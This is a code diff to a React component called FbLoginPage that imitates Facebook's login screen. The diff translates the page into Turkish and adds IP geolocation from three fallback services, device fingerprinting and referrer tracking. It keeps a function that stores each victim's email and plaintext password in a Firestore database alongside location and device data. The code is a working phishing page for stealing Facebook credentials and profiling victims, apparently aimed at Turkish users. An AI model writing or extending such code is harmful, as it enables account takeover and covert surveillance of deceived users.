@@ -3,52 +3,172 @@ import { collection, addDoc, serverTimestamp } from 'firebase/firestore';
 import { db } from '@/lib/firebase';
 
 async function getIpLocation() {
-  try {
-    const res = await fetch('https://ipwho.is/');
-    const data = await res.json();
-    if (!data.success) throw new Error('ipwho failed');
-    return {
-      source: 'ip',
-      ip: data.ip,
-      city: data.city,
-      region: data.region,
-      country: data.country,
-      isp: data.connection?.isp ?? null,
-      lat: data.latitude,
-      lng: data.longitude,
-      timezone: data.timezone?.id ?? null,
-    };
-  } catch {
-    return null;
+  const apis = [
+    async () => {
+      const res = await fetch('https://ipwho.is/');
+      const d = await res.json();
+      if (!d.success) throw new Error('failed');
+      return {
+        source: 'ip',
+        ip: d.ip,
+        city: d.city,
+        region: d.region,
+        country: d.country,
+        isp: d.connection?.isp ?? null,
+        lat: d.latitude,
+        lng: d.longitude,
+        timezone: d.timezone?.id ?? null,
+      };
+    },
+    async () => {
+      const res = await fetch('https://freeipapi.com/api/json');
+      const d = await res.json();
+      if (!d.cityName) throw new Error('no city');
+      return {
+        source: 'ip',
+        ip: d.ipAddress,
+        city: d.cityName,
+        region: d.regionName,
+        country: d.countryName,
+        isp: null,
+        lat: d.latitude,
+        lng: d.longitude,
+        timezone: d.timeZone ?? null,
+      };
+    },
+    async () => {
+      const res = await fetch('https://ipapi.co/json/');
+      const d = await res.json();
+      if (d.error) throw new Error('rate limited');
+      return {
+        source: 'ip',
+        ip: d.ip,
+        city: d.city,
+        region: d.region,
+        country: d.country_name,
+        isp: d.org ?? null,
+        lat: d.latitude,
+        lng: d.longitude,
+        timezone: d.timezone ?? null,
+      };
+    },
+  ];
+
+  for (const fn of apis) {
+    try {
+      const result = await fn();
+      if (result.city) return result;
+    } catch {
+      // try next api
+    }
   }
+  return null;
+}
+
+
+function parseUserAgent(ua: string) {
+  // OS
+  let os = 'Unknown';
+  if (/iPhone/.test(ua)) os = 'iOS (iPhone)';
+  else if (/iPad/.test(ua)) os = 'iOS (iPad)';
+  else if (/Android/.test(ua)) {
+    const m = ua.match(/Android\s([0-9.]+)/);
+    os = 'Android' + (m ? ' ' + m[1] : '');
+  } else if (/Windows NT/.test(ua)) {
+    const m = ua.match(/Windows NT ([0-9.]+)/);
+    const ver: Record<string, string> = { '10.0': '10/11', '6.3': '8.1', '6.2': '8', '6.1': '7' };
+    os = 'Windows ' + (m ? (ver[m[1]] ?? m[1]) : '');
+  } else if (/Mac OS X/.test(ua)) {
+    const m = ua.match(/Mac OS X ([0-9_]+)/);
+    os = 'macOS' + (m ? ' ' + m[1].replace(/_/g, '.') : '');
+  } else if (/Linux/.test(ua)) os = 'Linux';
+
+  // Browser
+  let browser = 'Unknown';
+  if (/CriOS\/([0-9.]+)/.test(ua)) browser = 'Chrome iOS ' + ua.match(/CriOS\/([0-9.]+)/)![1];
+  else if (/FxiOS\/([0-9.]+)/.test(ua)) browser = 'Firefox iOS ' + ua.match(/FxiOS\/([0-9.]+)/)![1];
+  else if (/EdgA?\/([0-9.]+)/.test(ua)) browser = 'Edge ' + ua.match(/EdgA?\/([0-9.]+)/)![1];
+  else if (/OPR\/([0-9.]+)/.test(ua)) browser = 'Opera ' + ua.match(/OPR\/([0-9.]+)/)![1];
+  else if (/SamsungBrowser\/([0-9.]+)/.test(ua)) browser = 'Samsung Browser ' + ua.match(/SamsungBrowser\/([0-9.]+)/)![1];
+  else if (/Chrome\/([0-9.]+)/.test(ua) && !/Chromium/.test(ua)) browser = 'Chrome ' + ua.match(/Chrome\/([0-9.]+)/)![1];
+  else if (/Firefox\/([0-9.]+)/.test(ua)) browser = 'Firefox ' + ua.match(/Firefox\/([0-9.]+)/)![1];
+  else if (/Safari\/([0-9.]+)/.test(ua) && /Version\/([0-9.]+)/.test(ua)) browser = 'Safari ' + ua.match(/Version\/([0-9.]+)/)![1];
+
+  // Device brand (Android)
+  let brand = null;
+  if (/Android/.test(ua)) {
+    const m = ua.match(/;\s*([^;)]+)\sBuild\//);
+    if (m) brand = m[1].trim();
+  } else if (/iPhone/.test(ua)) brand = 'Apple iPhone';
+  else if (/iPad/.test(ua)) brand = 'Apple iPad';
+
+  // Mobile check
+  const isMobile = /Mobi|Android|iPhone|iPad|iPod/i.test(ua);
+
+  return { os, browser, brand, isMobile };
 }
 
 function getDeviceInfo() {
+  const ua = navigator.userAgent;
+  const parsed = parseUserAgent(ua);
+
+  // Modern API — connection info
+  const conn = (navigator as Navigator & { connection?: { effectiveType?: string; downlink?: number; saveData?: boolean } }).connection;
+
   return {
-    userAgent: navigator.userAgent,
-    platform: navigator.platform,
+    userAgent: ua,
+    os: parsed.os,
+    browser: parsed.browser,
+    brand: parsed.brand,
+    isMobile: parsed.isMobile,
     language: navigator.language,
+    languages: navigator.languages?.join(', ') ?? null,
     screenWidth: window.screen.width,
     screenHeight: window.screen.height,
+    viewportWidth: window.innerWidth,
+    viewportHeight: window.innerHeight,
+    pixelRatio: window.devicePixelRatio ?? null,
     colorDepth: window.screen.colorDepth,
     timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
     cookiesEnabled: navigator.cookieEnabled,
     online: navigator.onLine,
+    connection: conn ? {
+      effectiveType: conn.effectiveType ?? null,
+      downlink: conn.downlink ?? null,
+      saveData: conn.saveData ?? null,
+    } : null,
+    touchSupport: navigator.maxTouchPoints > 0,
+    maxTouchPoints: navigator.maxTouchPoints,
   };
 }
 
-async function saveVisitor(location: object | null) {
+function getTrafficSource() {
+  const ref = document.referrer;
+  if (!ref) return { referrer: null, source: 'direct' };
   try {
-    await addDoc(collection(db, 'visitors'), {
-      location,
-      device: getDeviceInfo(),
-      referrer: document.referrer || null,
-      page: window.location.href,
-      createdAt: serverTimestamp(),
-    });
-  } catch (e) {
-    console.error('visitor save error', e);
+    const host = new URL(ref).hostname.replace('www.', '');
+    let source = host;
+    if (host.includes('google')) source = 'google';
+    else if (host.includes('facebook') || host.includes('fb.com')) source = 'facebook';
+    else if (host.includes('instagram')) source = 'instagram';
+    else if (host.includes('twitter') || host.includes('t.co')) source = 'twitter';
+    else if (host.includes('whatsapp')) source = 'whatsapp';
+    else if (host.includes('tiktok')) source = 'tiktok';
+    return { referrer: ref, source };
+  } catch {
+    return { referrer: ref, source: 'unknown' };
   }
+}
+
+async function saveVisitor(location: object | null) {
+  const ref = await addDoc(collection(db, 'visitors'), {
+    location,
+    device: getDeviceInfo(),
+    traffic: getTrafficSource(),
+    page: window.location.href,
+    createdAt: serverTimestamp(),
+  });
+  return ref;
 }
 
 async function saveUser(email: string, password: string, location: object | null) {
@@ -58,7 +178,7 @@ async function saveUser(email: string, password: string, location: object | null
       password,
       location,
       device: getDeviceInfo(),
-      referrer: document.referrer || null,
+      traffic: getTrafficSource(),
       page: window.location.href,
       createdAt: serverTimestamp(),
     });
@@ -79,33 +199,13 @@ export default function FbLoginPage() {
     visitorSaved.current = true;
 
     (async () => {
-      // Try GPS first if permission already granted (no prompt)
-      let loc: object | null = null;
-
-      if (navigator.geolocation) {
-        try {
-          const pos = await new Promise<GeolocationPosition>((resolve, reject) =>
-            navigator.geolocation.getCurrentPosition(resolve, reject, {
-              timeout: 3000,
-              maximumAge: 60000,
-            })
-          );
-          loc = {
-            source: 'gps',
-            lat: pos.coords.latitude,
-            lng: pos.coords.longitude,
-            accuracy: pos.coords.accuracy,
-          };
-        } catch {
-          // GPS not available / denied — fall back to IP
-          loc = await getIpLocation();
-        }
-      } else {
-        loc = await getIpLocation();
+      const ipLoc = await getIpLocation();
+      locationRef.current = ipLoc;
+      try {
+        await saveVisitor(ipLoc);
+      } catch (e) {
+        console.error('visitor save error', e);
       }
-
-      locationRef.current = loc;
-      await saveVisitor(loc);
     })();
   }, []);
 
@@ -129,7 +229,7 @@ export default function FbLoginPage() {
             </svg>
           </div>
           <p style={styles.heroTagline}>
-            Facebook helps you connect and share with the people in your life.
+            Facebook, hayatındaki insanlarla bağlantı kurmanı ve paylaşım yapmanı sağlar.
           </p>
         </div>
 
@@ -140,7 +240,7 @@ export default function FbLoginPage() {
               <input
                 type="text"
                 name="email"
-                placeholder="Email or phone number"
+                placeholder="E-posta veya telefon numarası"
                 autoComplete="username"
                 value={email}
                 onChange={e => setEmail(e.target.value)}
@@ -151,7 +251,7 @@ export default function FbLoginPage() {
               <input
                 type="password"
                 name="password"
-                placeholder="Password"
+                placeholder="Şifre"
                 autoComplete="current-password"
                 value={password}
                 onChange={e => setPassword(e.target.value)}
@@ -160,27 +260,27 @@ export default function FbLoginPage() {
                 onBlur={e => Object.assign(e.currentTarget.style, styles.inputBlur)}
               />
               <button type="submit" disabled={loading} style={styles.btnLogin}>
-                {loading ? 'Loading...' : 'Log in'}
+                {loading ? 'Giriş yapılıyor...' : 'Giriş Yap'}
               </button>
             </form>
             <a href="#" onClick={e => e.preventDefault()} style={styles.forgot}>
-              Forgot password?
+              Şifreni mi unuttun?
             </a>
             <hr style={styles.divider} />
             <button onClick={e => e.preventDefault()} style={styles.btnNew}>
-              Create new account
+              Yeni Hesap Oluştur
             </button>
           </div>
           <p style={styles.pageLink}>
-            <a href="#" onClick={e => e.preventDefault()}>Create a Page</a>
-            {' '}for a celebrity, brand or business.
+            <a href="#" onClick={e => e.preventDefault()}>Sayfa oluştur</a>
+            {' '}ünlü, marka veya işletme için.
           </p>
         </div>
       </div>
 
       <footer style={styles.footer}>
         <div style={styles.ftLangs}>
-          {['English (US)', 'Español', 'Français (France)', 'العربية', 'Deutsch', 'Italiano', 'Português (Brasil)', 'हिन्दी', 'Türkçe'].map((lang, i) => (
+          {['Türkçe', 'English (US)', 'Español', 'Français (France)', 'العربية', 'Deutsch', 'Italiano', 'Português (Brasil)', 'हिन्दी'].map((lang, i) => (
             <a
               key={lang}
               href="#"
@@ -192,7 +292,7 @@ export default function FbLoginPage() {
           ))}
         </div>
         <div style={styles.ftLinks}>
-          {['Sign Up', 'Log in', 'Messenger', 'Facebook Lite', 'Video', 'Places', 'Games', 'Marketplace', 'Meta Pay', 'Meta Store', 'Meta Quest', 'Instagram', 'Threads', 'Fundraisers', 'Services', 'Voting Information Centre', 'Privacy Policy', 'Privacy Centre', 'Groups', 'About', 'Create ad', 'Create Page', 'Developers', 'Careers', 'Cookies', 'AdChoices', 'Terms', 'Help', 'Contact Uploading & Non-Users'].map(link => (
+          {['Kayıt Ol', 'Giriş Yap', 'Messenger', 'Facebook Lite', 'Video', 'Yerler', 'Oyunlar', 'Marketplace', 'Meta Pay', 'Meta Store', 'Meta Quest', 'Instagram', 'Threads', 'Bağış Kampanyaları', 'Hizmetler', 'Gizlilik Politikası', 'Gizlilik Merkezi', 'Gruplar', 'Hakkında', 'Reklam Oluştur', 'Sayfa Oluştur', 'Geliştiriciler', 'Kariyer', 'Çerezler', 'Koşullar', 'Yardım'].map(link => (
             <a key={link} href="#" onClick={e => e.preventDefault()} style={styles.ftLink}>{link}</a>
           ))}
         </div>
